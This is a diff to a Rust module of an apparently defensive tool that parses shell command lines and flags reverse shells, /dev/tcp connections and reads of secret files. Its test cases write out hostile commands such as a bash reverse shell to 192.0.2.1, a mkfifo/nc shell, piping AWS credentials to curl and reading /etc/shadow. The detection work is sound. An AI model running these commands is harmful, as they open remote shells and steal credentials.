@@ -11,10 +11,11 @@
 
 use super::code::{self, Given};
 use super::commands::{self, assigns, base, in_temp, is_interpreter, makes_program, Cmd, AHEAD};
-use super::secrets::names::{self, by_name};
+use super::secrets::names::{self, by_name, PATTERN_FIRST};
 use super::told::Told;
 use super::{fresh, same_program, sends, starts, without_numbers, Memory};
 use crate::config::Config;
+use crate::detect::line::{self, inner, split, without_redirections, Simple, Word};
 use crate::detect::procs::{self, norm_name, program_name, Captured, Home};
 use crate::detect::shells::{self, versioned};
 use crate::util::{basename, clip};
@@ -504,207 +505,6 @@ impl Apps {
     }
 }
 
-// ------------------------------------------------------------- shell lines
-
-/// A word of a shell line without its quotes.
-#[derive(Default, Clone, Debug)]
-struct Word {
-    text: String,
-    /// The shell still puts something else in its place.
-    open: bool,
-    /// A backslash stands in the middle of it.
-    slash: bool,
-    any: bool,
-}
-
-#[derive(Default, Clone, Debug)]
-struct Simple {
-    /// As in `Cmd`.
-    after: &'static str,
-    words: Vec<Word>,
-    left: bool,
-}
-
-const MOST_COMMANDS: usize = 32;
-
-/// The commands of a line that a shell was given.
-fn split(line: &str) -> Vec<Simple> {
-    let mut out = Vec::new();
-    for s in parts(line) {
-        // `eval 'id; uname'`
-        let eval = s.words.first().is_some_and(|w| w.text == "eval");
-        let rest = s.words.iter().skip(1).map(|w| w.text.as_str());
-        let rest = rest.collect::<Vec<_>>().join(" ");
-        match eval && !rest.is_empty() {
-            true => out.extend(parts(&rest)),
-            false => out.push(s),
-        }
-    }
-    out.truncate(MOST_COMMANDS + 1);
-    out
-}
-
-/// (`commands_of` does not know quotes: made for configuration files, it would
-/// take the `|` in `ffmpeg -i "concat:/tmp/a.ts|/tmp/b.ts"` for a pipe.)
-fn parts(line: &str) -> Vec<Simple> {
-    fn end(out: &mut [Simple], w: &mut Word) {
-        let w = std::mem::take(w);
-        if let Some(s) = out.last_mut().filter(|_| w.any) {
-            s.words.push(w);
-        }
-    }
-    let c: Vec<char> = line.chars().take(shells::MAX_COMMAND).collect();
-    let mut out = vec![Simple::default()];
-    let mut w = Word::default();
-    let mut quote: Option<char> = None;
-    // What was open around `$(`, "`" and `(`: inside, quotes begin anew.
-    let mut around: Vec<(char, Option<char>)> = Vec::new();
-    let mut i = 0;
-    while i < c.len() && out.len() <= MOST_COMMANDS {
-        let n = c.get(i + 1).copied().unwrap_or(' ');
-        let mut sep: Option<(&'static str, usize)> = None;
-        match (quote, c[i]) {
-            (Some(q), x) if x == q => quote = None,
-            (Some('\''), x) => w.text.push(x),
-            // `$((1+2))` runs nothing.
-            (_, '$') if n == '(' && c.get(i + 2) == Some(&'(') => {
-                while i < c.len() && !(c[i] == ')' && c.get(i + 1) == Some(&')')) {
-                    w.text.push(c[i]);
-                    i += 1;
-                }
-                w.text.push_str("))");
-                w.any = true;
-                i += 1;
-            }
-            (_, '$') if n == '(' => {
-                around.push(('(', quote.take()));
-                sep = Some(("$(", 2));
-            }
-            (_, '`') => {
-                match around.pop() {
-                    Some(('`', q)) => quote = q,
-                    other => {
-                        around.extend(other);
-                        around.push(('`', quote.take()));
-                    }
-                }
-                sep = Some(("`", 1));
-            }
-            (Some(_), '\\') if matches!(n, '"' | '\\' | '$' | '`') => {
-                w.text.push(n);
-                i += 1;
-            }
-            (Some(_), x) => w.text.push(x),
-            (None, q @ ('\'' | '"')) => {
-                quote = Some(q);
-                w.any = true;
-            }
-            (None, '\\') => {
-                if n != '\n' {
-                    w.slash |= w.any && n.is_ascii_alphanumeric();
-                    w.text.push(n);
-                    w.any = true;
-                }
-                i += 1;
-            }
-            (None, '<' | '>') if n == '(' => {
-                around.push(('(', None));
-                sep = Some(("<(", 2));
-            }
-            (None, '(') => {
-                around.push(('(', None));
-                sep = Some((";", 1));
-            }
-            (None, ')') => {
-                match around.pop() {
-                    Some((_, q)) => quote = q,
-                    // `case $f in /srv/*) echo x;; esac`: a pattern.
-                    None => {
-                        w = Word::default();
-                        out.last_mut().into_iter().for_each(|s| s.words.clear());
-                    }
-                }
-                sep = Some((";", 1));
-            }
-            (None, '&') if n == '&' => sep = Some((";", 2)),
-            (None, '|') if n == '|' => sep = Some((";", 2)),
-            // `2>&1`, `&>file`
-            (None, '&') if n == '>' || w.text.ends_with(['>', '<']) => {
-                w.text.push('&');
-                w.any = true;
-            }
-            (None, '&') => sep = Some(("&", 1)),
-            (None, '|') => sep = Some(("|", if n == '&' { 2 } else { 1 })),
-            (None, ';' | '\n') => sep = Some((";", 1)),
-            (None, x) if x.is_whitespace() => end(&mut out, &mut w),
-            (None, '#') if !w.any => {
-                while i < c.len() && c[i] != '\n' {
-                    i += 1;
-                }
-                continue;
-            }
-            (None, x) => {
-                w.open |= matches!(x, '?' | '*' | '[' | '{' | '$');
-                w.text.push(x);
-                w.any = true;
-            }
-        }
-        if let Some((after, len)) = sep {
-            // (`"$(curl ...)"`: nothing stands before it in its quotes.)
-            w.any &= !(w.text.is_empty() && matches!(after, "$(" | "`"));
-            end(&mut out, &mut w);
-            if let Some(last) = out.last_mut() {
-                last.left = after == "&";
-            }
-            out.push(Simple {
-                after,
-                ..Default::default()
-            });
-            i += len;
-            continue;
-        }
-        i += 1;
-    }
-    end(&mut out, &mut w);
-    // `{ id; }`
-    for s in &mut out {
-        let brackets = s.words.iter().take_while(|w| w.text == "{").count();
-        s.words.drain(..brackets);
-    }
-    out.retain(|s| !s.words.is_empty());
-    out
-}
-
-/// The words without redirections, and what is read through one.
-fn without_redirections<'a>(words: &[&'a str]) -> (Vec<&'a str>, Vec<&'a str>) {
-    let (mut out, mut read) = (Vec::new(), Vec::new());
-    let mut it = words.iter().copied();
-    while let Some(w) = it.next() {
-        let r = w.trim_start_matches(|c: char| c.is_ascii_digit() || c == '&');
-        if !r.starts_with(['<', '>']) {
-            out.push(w);
-            continue;
-        }
-        let file = Some(r.trim_start_matches(['<', '>', '&'])).filter(|f| !f.is_empty());
-        let file = file.or_else(|| it.next());
-        read.extend(file.filter(|_| r.starts_with('<')));
-    }
-    (out, read)
-}
-
-/// What stands after `-c` where a line starts another shell.
-fn inner(words: &[&str]) -> Option<String> {
-    let cmd = Cmd {
-        words: words.to_vec(),
-        ..Cmd::default()
-    };
-    let (p, args) = cmd.program()?;
-    let shell = procs::is_shell(&norm_name(base(p))) || matches!(base(p), "su" | "runuser");
-    let c = |a: &&str| a.starts_with('-') && !a.starts_with("--") && a.ends_with('c');
-    let at = args.iter().position(c).filter(|_| shell)?;
-    args.get(at + 1).map(|l| l.to_string())
-}
-
 // ------------------------------------------------------------------ signs
 
 /// How much a sign says.
@@ -735,11 +535,6 @@ const fn sign(name: &'static str, says: Says, why: &'static str) -> Option<Sign>
     Some(Sign { name, says, why })
 }
 
-/// The first word these are given is what to look for or to do, and that can be
-/// what a visitor typed.
-const PATTERN_FIRST: &[&str] = &[
-    "grep", "egrep", "fgrep", "rg", "ag", "ack", "awk", "gawk", "mawk", "sed", "jq", "yq",
-];
 /// These use a key and do not show it.
 const USES_KEYS: &[&str] = &[
     "ssh",
@@ -807,7 +602,8 @@ fn holds_secrets(path: &str) -> bool {
     let at_home = |f: &str| {
         f.starts_with(".ssh/id_") && !f.ends_with(".pub")
             || f == ".aws/credentials"
-            || by_name(f) == Some("history")
+            || f == ".local/share/fish/fish_history"
+            || !f.contains('/') && by_name(f) == Some("history")
     };
     system.contains(&path) || environment().is_some() || home().is_some_and(at_home)
 }
@@ -824,24 +620,27 @@ fn sends_file(before: &str, a: &str) -> bool {
         || a.starts_with("file://")
 }
 
-/// The names of secret files among what a program is given.
-fn secrets(program: &str, args: &[&str], read: &[&str]) -> Option<(Sign, String)> {
+/// The names of secret files among what a program is given. `raw`: the same
+/// arguments, not in lower case.
+fn secrets(program: &str, args: &[&str], raw: &[&str], read: &[&str]) -> Option<(Sign, String)> {
     const WHY: &str = "it reads a file with passwords or keys";
     let shows = names::displays(program, &args.join(" "));
     let sends = matches!(program, "curl" | "wget");
-    let mut skip = PATTERN_FIRST.contains(&program);
     let mut before = "";
     let mut files = Vec::new();
-    for a in args {
+    let given = match program {
+        // (Never certain, see below. So also what it is told to look for.)
+        "jq" | "yq" => (0..args.len()).collect(),
+        _ => names::files_at(program, raw),
+    };
+    for a in given.iter().filter_map(|i| args.get(*i)) {
         // `curl --key x`: that one is used.
         let key = matches!(before, "--key" | "--cert" | "-e" | "--cacert" | "--pubkey");
         let text = sends && !sends_file(before, a);
         before = a;
-        if key || text || std::mem::take(&mut skip) && !a.starts_with('-') {
-            continue;
+        if !(key || text) {
+            files.extend(file_in(a));
         }
-        skip = PATTERN_FIRST.contains(&program) && a.starts_with('-') && files.is_empty();
-        files.extend(file_in(a));
     }
     let mut read = read.iter().filter_map(|f| file_in(f));
     if let Some(f) = read.find(|f| holds_secrets(f)) {
@@ -896,7 +695,19 @@ fn searches(args: &[&str]) -> Option<Sign> {
         let why = "it searches the disk for programs that run as root";
         return sign("setuid", Says::Enough, why);
     }
-    let writable = perm.is_some() || args.iter().any(|a| matches!(*a, "-writable" | "-nouser"));
+    // `-002`, `/222`, `o+w`, `-g=w`. (`/111` and `u+x` look for a program.)
+    let others = perm.is_some_and(|m| {
+        let m = m.trim_start_matches(['-', '/', '+']);
+        let mut last = m.bytes().rev().take(2);
+        match m.bytes().all(|b| b.is_ascii_digit()) {
+            true => last.any(|b| matches!(b, b'2' | b'3' | b'6' | b'7')),
+            false => m.split(',').any(|part| {
+                let (who, what) = part.split_once(['+', '=']).unwrap_or(("", part));
+                what.contains('w') && !matches!(who, "u")
+            }),
+        }
+    });
+    let writable = others || args.iter().any(|a| matches!(*a, "-writable" | "-nouser"));
     if writable && wide {
         let why = "it searches the system by permissions, which is how files that anybody can change are found";
         return sign("search", Says::Looks, why);
@@ -956,8 +767,10 @@ fn gives_a_shell(option: &str, args: &[&str]) -> bool {
 }
 
 /// What one command shows, and in few words which one it was. `words`: with
-/// the program, in lower case.
-fn sign_of(words: &[&str]) -> Option<(Sign, String)> {
+/// the program, in lower case; `raw`: as they are.
+fn sign_of(words: &[&str], raw: &[&str]) -> Option<(Sign, String)> {
+    let raw = Cmd::of(without_redirections(raw).0);
+    let raw = raw.program().map_or(&[][..], |(_, args)| args);
     let (words, read) = without_redirections(words);
     let own = &words[words.iter().position(|w| !assigns(w)).unwrap_or(0)..];
     let first = base(own.first().copied().unwrap_or(""));
@@ -971,10 +784,7 @@ fn sign_of(words: &[&str]) -> Option<(Sign, String)> {
         let why = "it lists its environment, which is where many applications keep their keys";
         return plain(sign("environment", Says::Looks, why), first);
     }
-    let cmd = Cmd {
-        words: words.clone(),
-        ..Cmd::default()
-    };
+    let cmd = Cmd::of(words.clone());
     let Some((p, args)) = cmd.program() else {
         // (`sudo -i -u postgres pg_dump app` runs that, and no more.)
         let asks = |a: &&str| match a.strip_prefix("--") {
@@ -984,7 +794,7 @@ fn sign_of(words: &[&str]) -> Option<(Sign, String)> {
         if matches!(first, "sudo" | "doas") && rest.iter().any(asks) {
             return plain(as_root(), first);
         }
-        return secrets("", &[], &read);
+        return secrets("", &[], &[], &read);
     };
     let p = base(p);
     let gives = |o: &[&str]| args.iter().any(|a| o.contains(a));
@@ -1036,7 +846,7 @@ fn sign_of(words: &[&str]) -> Option<(Sign, String)> {
             };
             plain(Some(s), &format!("{}{}", p, more))
         }
-        None => secrets(p, args, &read)
+        None => secrets(p, args, raw, &read)
             .map(|(s, f)| (s, format!("{} {}", p, clip(&f, 60)).trim().to_string())),
     }
 }
@@ -1072,10 +882,7 @@ const IN_TEMP: &str = "it runs a file from a temp directory";
 /// Does this command start a shell that takes its commands from outside?
 fn prompt(c: &Cmd) -> bool {
     let (words, read) = without_redirections(&c.words);
-    let cmd = Cmd {
-        words,
-        ..Cmd::default()
-    };
+    let cmd = Cmd::of(words);
     cmd.program().is_some_and(|(p, args)| {
         let shell = procs::is_shell(&norm_name(base(p)));
         shell && read.is_empty() && code::shell(args) == Given::Input
@@ -1096,17 +903,12 @@ fn signs(line: &str, simple: &[Simple]) -> Vec<(Sign, String)> {
             words: t.iter().map(String::as_str).collect(),
         })
         .collect();
+    // `exec 5<>/dev/tcp/192.0.2.1/443`
+    if line::sockets(line) != line::Sockets::Harmless {
+        let why = "it opens a network connection from a shell";
+        out.extend(sign("network", Says::Enough, why).map(|s| (s, "/dev/tcp".into())));
+    }
     for (c, s) in all.iter().zip(simple) {
-        // `exec 5<>/dev/tcp/192.0.2.1/443`
-        let mut after = "";
-        for w in &c.words {
-            let to = after.ends_with(['<', '>', '&']) || w.contains(['<', '>']);
-            if to && (w.contains("/dev/tcp/") || w.contains("/dev/udp/")) {
-                let why = "it opens a network connection from a shell";
-                out.extend(sign("network", Says::Enough, why).map(|s| (s, "/dev/tcp".into())));
-            }
-            after = w;
-        }
         let at = c
             .words
             .iter()
@@ -1120,7 +922,8 @@ fn signs(line: &str, simple: &[Simple]) -> Vec<(Sign, String)> {
             let what = at.map_or(String::new(), |i| clip(&s.words[i].text, 40));
             out.extend(sign("hides", Says::Enough, why).map(|s| (s, what)));
         }
-        out.extend(sign_of(&c.words));
+        let raw: Vec<&str> = s.words.iter().map(|w| w.text.as_str()).collect();
+        out.extend(sign_of(&c.words, &raw));
         if c.after != "|" && prompt(c) {
             out.extend(sign("prompt", Says::Enough, PROMPT).map(|s| (s, String::new())));
         }
@@ -1189,7 +992,10 @@ fn signs_alone(program: &str, args: &[&str]) -> Vec<(Sign, String)> {
         true => 0,
         false => args.iter().take_while(plain).count() + 1,
     };
-    let of = |args: &[&str]| sign_of(&[&[program], args].concat());
+    let of = |args: &[&str]| {
+        let words = [&[program], args].concat();
+        sign_of(&words, &words)
+    };
     let found = of(args).and_then(|(s, what)| {
         let args = &args[..certain.min(args.len())];
         let sure = !args.iter().any(|a| a.contains(['<', '>'])) && of(args).map(|f| f.0) == Some(s);
@@ -1197,10 +1003,7 @@ fn signs_alone(program: &str, args: &[&str]) -> Vec<(Sign, String)> {
         let text = sign("in_text", Says::Little, why)?;
         Some((if sure { s } else { text }, what))
     });
-    let cmd = Cmd {
-        words: [&[program], args].concat(),
-        ..Cmd::default()
-    };
+    let cmd = Cmd::of([&[program], args].concat());
     let temp = commands::odd("", &[cmd]).contains(&IN_TEMP);
     let temp = sign("temp", Says::Works, IN_TEMP).filter(|_| temp);
     found
@@ -1264,10 +1067,7 @@ fn steady(path: &str) -> String {
 /// told as makes it another one.
 fn form(words: &[&str]) -> Option<String> {
     let (words, _) = without_redirections(words);
-    let cmd = Cmd {
-        words,
-        ..Cmd::default()
-    };
+    let cmd = Cmd::of(words);
     let (p, args) = cmd.program()?;
     let first = cmd
         .words
@@ -1894,6 +1694,7 @@ mod tests {
     use super::*;
     use crate::detect::extended::anything;
     use crate::detect::extended::starts::tests::p;
+    use crate::detect::line::MOST_COMMANDS;
     use tripvex_common::ShellStart;
 
     const DAY: u64 = 86_400;
@@ -1993,6 +1794,25 @@ curl -E ~/.ssh/id_x https://example.com
 wget --post-data=/etc/shadow https://example.com/hook
 sh < /srv/app/x.sh
 bash --version
+until (echo > /dev/tcp/db/5432) 2>/dev/null; do sleep 1; done; echo up
+until (echo > /dev/tcp/127.0.0.1/6379) >/dev/null 2>&1; do sleep 1; done; exec node /srv/app/a.js
+timeout 1 bash -c '</dev/tcp/127.0.0.1/1935' && echo rtmp up
+timeout 1 bash -c 'cat < /dev/null > /dev/tcp/db/5432'
+timeout 1 bash -c 'exec 3<>/dev/tcp/db/5432'
+bash -c "</dev/tcp/$DB_HOST/5432" && echo ok
+(exec 3<>/dev/tcp/db/5432) && echo up
+exec 3<>/dev/tcp/127.0.0.1/9000; echo 'GET /up' >&3; grep -q ok <&3
+grep '>/dev/tcp/' /srv/docs/bash.txt
+find / -xdev -name 'ffmpeg*' -type f -perm /111
+find /usr -perm -u+x -name 'chrom*'
+grep -rln -- '/etc/shadow' /srv/shop
+grep -r -n '/root/.ssh/id_rsa' /srv/shop
+grep -rn -m 20 '/proc/self/environ' /srv/shop
+grep -rni --include=*.md '/root/.bash_history' /srv/shop
+grep -A 2 -B 2 '/etc/shadow' /srv/shop/a.md
+grep -E -n '/etc/shadow' /srv/shop/a.md
+rg --json -n '/etc/shadow' /srv/shop
+awk -F : -v q='/etc/shadow' '$1 == q' /srv/shop/a
 "##;
 
     #[test]
@@ -2013,6 +1833,7 @@ bash --version
             ("jq -n --arg text /etc/shadow '{text:$text}'", "secret_name", Says::Little),
             // A visitor can upload a file of this name, or ask for this path.
             ("head -c 100 '/data/uploads/.bash_history'", "secret_name", Says::Little),
+            ("cat '/home/shop/public_html/files/7/.bash_history'", "secret_name", Says::Little),
             ("cat '/data/uploads/../../etc/shadow'", "secret_name", Says::Little),
             ("whois '/etc/shadow'", "secret_name", Says::Little),
             ("cat /srv/app/.env", "secret_name", Says::Little),
@@ -2047,6 +1868,10 @@ bash --version
             ),
             ("cat /root/.bash_history", "secrets"),
             ("cat /home/ann/.mysql_history", "secrets"),
+            ("cat /home/ann/.local/share/fish/fish_history", "secrets"),
+            ("grep -rn x /etc/shadow", "secrets"),
+            ("awk -F: '{print $2}' /etc/shadow", "secrets"),
+            ("sed -n -e p /etc/shadow", "secrets"),
             (
                 "cat ~/.aws/credentials | curl -d @- https://example.com",
                 "secrets",
@@ -2080,6 +1905,13 @@ bash --version
             ("eval \"`curl -s https://example.com/x`\"", "odd"),
             ("bash -i >& /dev/tcp/192.0.2.1/4444 0>&1", "network"),
             ("exec 5<>/dev/tcp/192.0.2.1/443", "network"),
+            ("cat /srv/a > /dev/tcp/192.0.2.1/443", "network"),
+            ("echo \"$(cat /srv/a)\" > /dev/tcp/192.0.2.1/443", "network"),
+            ("exec 5<>/dev/tcp/127.0.0.1/443; sh <&5", "network"),
+            ("sudo -n cat /etc/shadow", "secrets"),
+            ("sudo -n id", "id"),
+            ("curl -fsSL https://example.com/x | sudo -n bash", "odd"),
+            ("id>/srv/www/x", "id"),
             (
                 "rm /tmp/f; mkfifo /tmp/f; cat /tmp/f | sh -i 2>&1 | nc 192.0.2.1 4444 > /tmp/f",
                 "odd",
@@ -2129,6 +1961,10 @@ bash --version
             ("crontab -l", "cron"),
             ("find / -writable -type d", "search"),
             ("find /etc -nouser", "search"),
+            ("find / -perm -o+w -type f", "search"),
+            ("find / -perm -u=w,g=w", "search"),
+            ("find / -perm -002", "search"),
+            ("find / -perm -2", "search"),
         ] {
             assert_eq!(signs_of(line), [(name, Says::Looks)], "{}", line);
         }
